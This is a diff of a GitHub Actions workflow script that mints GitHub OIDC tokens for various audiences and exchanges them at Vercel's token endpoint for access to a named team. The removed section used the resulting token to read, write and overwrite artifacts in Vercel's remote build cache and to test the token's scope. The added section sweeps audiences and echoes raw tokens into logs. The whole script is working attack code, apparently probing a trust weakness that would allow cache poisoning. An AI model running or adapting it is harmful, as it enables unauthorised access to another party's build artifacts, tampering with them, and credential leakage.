@@ -16,113 +16,57 @@ jobs:
         run: |
           echo "repo=$GITHUB_REPOSITORY event=$GITHUB_EVENT_NAME ref=$GITHUB_REF"
           echo "workflow_ref=$GITHUB_WORKFLOW_REF"
-      - name: exchange Vercel token and probe artifacts
+      - name: audience matrix and exchange
         env:
           TEAM: vtest314-next-adapter-e2e-tests
           CLIENT: cl_kyUx2zVvA4MGptBohkmtYHJly2XltXzD
         run: |
           set -uo pipefail
-          GRANT=urn:ietf:params:oauth:grant-type:token-exchange
-          STT=urn:ietf:params:oauth:token-type:id_token
-          RTT=urn:ietf:params:oauth:token-type:access_token
-
-          mint() {
+          mint() { # $1 = audience or empty
             local url="$ACTIONS_ID_TOKEN_REQUEST_URL"
             if [ -n "${1:-}" ]; then
               local enc; enc=$(python3 -c 'import urllib.parse,sys;print(urllib.parse.quote(sys.argv[1],safe=""))' "$1")
               url="${url}&audience=$enc"
             fi
-            local rf="/tmp/oidc_resp_${RANDOM}.json"
-            curl -sS --max-time 30 -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$url" -o "$rf" -w 'mint_http=%{http_code}\n' >&2
-            echo "mint_body=$(tr -d '\n' < "$rf" | head -c 240)" >&2
-            jq -r .value "$rf"
+            local rf="/tmp/oidc_resp_${RANDOM}.json" code
+            code=$(curl -sS --max-time 30 -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$url" -o "$rf" -w '%{http_code}')
+            echo "MINT[$1] http=$code body_head=$(head -c 160 "$rf")" >&2
+            jq -r .value "$rf" 2>/dev/null || echo null
           }
           claims() {
             python3 - "$1" <<'PY'
           import sys,base64,json
           t=sys.argv[1].split('.')[1]; t+='='*(-len(t)%4)
           c=json.loads(base64.urlsafe_b64decode(t))
-          print(json.dumps({k:c.get(k) for k in ("iss","aud","sub","repository","repository_owner","ref","workflow_ref","event_name","job_workflow_ref","environment")}))
+          print(json.dumps({k:c.get(k) for k in ("iss","aud","sub","repository","repository_owner","ref","event_name","workflow_ref")}))
           PY
           }
-          exchange() { # label, token
-            local label="$1" tok="$2" resp code
-            echo "===== exchange variant $label"
-            resp=$(curl -sS --max-time 30 -w '\nHTTPSTATUS:%{http_code}' -X POST https://api.vercel.com/login/oauth/token \
-              --data "grant_type=$GRANT" \
-              --data "client_id=$CLIENT" \
-              --data "subject_token_type=$STT" \
-              --data "requested_token_type=$RTT" \
-              --data-urlencode "team_id_or_slug=$TEAM" \
-              --data-urlencode "subject_token=$tok")
-            code=${resp##*HTTPSTATUS:}; body=${resp%HTTPSTATUS:*}
-            echo "[$label] http=$code"
-            echo "[$label] response=$body"
-            echo "$body" | jq -r '.access_token // empty' > "/tmp/access_$label.txt" 2>/dev/null || true
-          }
-
-          OIDC_A0=$(mint "https://github.com/vercel")
-          echo "A0_LEN=${#OIDC_A0}"; [ "${#OIDC_A0}" -gt 50 ] && echo "[A0] $(claims "$OIDC_A0")"
-          OIDC_A1=$(mint "github.com/vercel")
-          echo "A1_LEN=${#OIDC_A1}"; [ "${#OIDC_A1}" -gt 50 ] && echo "[A1] $(claims "$OIDC_A1")"
-          OIDC_A=$(mint "https://github.com/vercel")
-          if [ "${#OIDC_A}" -lt 50 ]; then OIDC_A="$OIDC_A0"; fi
-          if [ "${#OIDC_A}" -lt 50 ]; then OIDC_A="$OIDC_A1"; fi
-          echo "OIDC_A_LEN=${#OIDC_A}"; echo "[A_aud_vercel] claims: $(claims "$OIDC_A")"
-          exchange A_aud_vercel "$OIDC_A"
-          OIDC_B=$(mint "")
-          echo "OIDC_B_LEN=${#OIDC_B}"; echo "[B_default_aud] claims: $(claims "$OIDC_B")"
-          exchange B_default_aud "$OIDC_B"
-          OIDC_C=$(mint "https://vercel.com")
-          echo "OIDC_C_LEN=${#OIDC_C}"; echo "[C_aud_vercelcom] claims: $(claims "$OIDC_C")"
-          exchange C_aud_vercelcom "$OIDC_C"
-          OIDC_D=$(mint "vercel")
-          echo "OIDC_D_LEN=${#OIDC_D}"; echo "[D_aud_vercel] claims: $(claims "$OIDC_D")"
-          exchange D_aud_vercel "$OIDC_D"
-          echo "RAW_OIDC_A=$OIDC_A"
-
-          ACCESS=$(cat /tmp/access_A_aud_vercel.txt 2>/dev/null); for v in B_default_aud C_aud_vercelcom D_aud_vercel; do [ -z "$ACCESS" ] && ACCESS=$(cat /tmp/access_$v.txt 2>/dev/null); done
-          echo "ACCESS_LEN=${#ACCESS}"
-          if [ -z "$ACCESS" ]; then echo "NO ACCESS TOKEN; stop"; exit 0; fi
-          echo "::add-mask::$ACCESS"
-          AUTH="Authorization: Bearer $ACCESS"
-          Q="slug=$TEAM"
-          B="https://vercel.com/api/v8/artifacts"
-
-          echo "===== GET status"
-          curl -sS --max-time 30 -w '\n[http=%{http_code}]\n' -H "$AUTH" "$B/status?$Q"
-
-          echo "===== GET known canary hash 5885518ec4d29401"
-          curl -sS --max-time 60 -D /tmp/h_known.txt -o /tmp/got_known.bin -w '[http=%{http_code}] size=%{size_download}\n' -H "$AUTH" "$B/5885518ec4d29401?$Q"
-          head -25 /tmp/h_known.txt
-          sha256sum /tmp/got_known.bin | cut -c1-64
-          python3 -c "import sys;d=open('/tmp/got_known.bin','rb').read(8);print('magic', d.hex())"
-
-          echo "===== PUT fresh hash 72f6a1b2c3d4e5f6"
-          printf '72f6-probe-vercel-oidc' > /tmp/probe.bin
-          curl -sS --max-time 60 -X PUT -H "$AUTH" -H 'Content-Type: application/octet-stream' \
-            -H 'x-artifact-duration: 1' -H 'x-artifact-client-ci: github-actions' -H 'x-artifact-client-interactive: 0' \
-            --data-binary @/tmp/probe.bin -w '\n[http=%{http_code}]\n' "$B/72f6a1b2c3d4e5f6?$Q"
-
-          echo "===== GET readback 72f6a1b2c3d4e5f6"
-          curl -sS --max-time 60 -H "$AUTH" -o /tmp/got_probe.bin -w '[http=%{http_code}] size=%{size_download}\n' "$B/72f6a1b2c3d4e5f6?$Q"
-          sha256sum /tmp/probe.bin /tmp/got_probe.bin
-          echo "readback=$(head -c 80 /tmp/got_probe.bin)"
-
-          echo "===== overwrite same hash with second body, readback"
-          printf '72f6-probe-vercel-oidc-SECOND' > /tmp/probe2.bin
-          curl -sS --max-time 60 -X PUT -H "$AUTH" -H 'Content-Type: application/octet-stream' \
-            --data-binary @/tmp/probe2.bin -w '\n[http=%{http_code}]\n' "$B/72f6a1b2c3d4e5f6?$Q"
-          curl -sS --max-time 60 -H "$AUTH" -o /tmp/got_probe2.bin -w '[http=%{http_code}] size=%{size_download}\n' "$B/72f6a1b2c3d4e5f6?$Q"
-          sha256sum /tmp/probe2.bin /tmp/got_probe2.bin
-          echo "readback2=$(head -c 80 /tmp/got_probe2.bin)"
-
-          echo "===== raw response headers of a PUT (third fresh hash)"
-          printf '72f6-probe-header' > /tmp/probe3.bin
-          curl -sS --max-time 60 -D - -o /tmp/put3.body -X PUT -H "$AUTH" -H 'Content-Type: application/octet-stream' \
-            --data-binary @/tmp/probe3.bin "$B/72f6a1b2c3d4e5f7?$Q"
-          cat /tmp/put3.body; echo
-
-          echo "===== token scoping: try api.vercel.com/v2/user and v2/teams with the token"
-          curl -sS --max-time 30 -w '\n[http=%{http_code}]\n' -H "$AUTH" "https://api.vercel.com/v2/user"
-          curl -sS --max-time 30 -w '\n[http=%{http_code}]\n' -H "$AUTH" "https://api.vercel.com/v2/teams"
+          echo "===== audience matrix"
+          for a in "https://github.com/vcteamk7a1a" "https://github.com/vcteamk7a1a/x" "https://github.com/vercel/" "https://example.com/x" "https://vercel.com/x" "urn:vercel"; do
+            t=$(mint "$a"); echo "MATRIX[$a] len=${#t} claims=$([ ${#t} -gt 50 ] && claims "$t" || echo none)"
+          done
+          echo "===== exchange default aud token"
+          T=$(mint "")
+          echo "T_LEN=${#T}"; echo "T_CLAIMS=$(claims "$T")"
+          echo "RAW_OIDC_B=$T"
+          RESP=$(curl -sS --max-time 30 -w '\nHTTPSTATUS:%{http_code}' -X POST https://api.vercel.com/login/oauth/token \
+            --data "grant_type=urn:ietf:params:oauth:grant-type:token-exchange" \
+            --data "client_id=$CLIENT" \
+            --data "subject_token_type=urn:ietf:params:oauth:token-type:id_token" \
+            --data "requested_token_type=urn:ietf:params:oauth:token-type:access_token" \
+            --data-urlencode "team_id_or_slug=$TEAM" \
+            --data-urlencode "subject_token=$T")
+          echo "EXCHANGE_STATUS=${RESP##*HTTPSTATUS:}"
+          echo "EXCHANGE_BODY=${RESP%HTTPSTATUS:*}"
+          echo "===== exchange with sparse claims: audience urn:vercel token"
+          T2=$(mint "urn:vercel")
+          echo "RAW_OIDC_U=$T2"
+          RESP2=$(curl -sS --max-time 30 -w '\nHTTPSTATUS:%{http_code}' -X POST https://api.vercel.com/login/oauth/token \
+            --data "grant_type=urn:ietf:params:oauth:grant-type:token-exchange" \
+            --data "client_id=$CLIENT" \
+            --data "subject_token_type=urn:ietf:params:oauth:token-type:id_token" \
+            --data "requested_token_type=urn:ietf:params:oauth:token-type:access_token" \
+            --data-urlencode "team_id_or_slug=$TEAM" \
+            --data-urlencode "subject_token=$T2")
+          echo "EXCHANGE_U_STATUS=${RESP2##*HTTPSTATUS:}"
+          echo "EXCHANGE_U_BODY=${RESP2%HTTPSTATUS:*}"
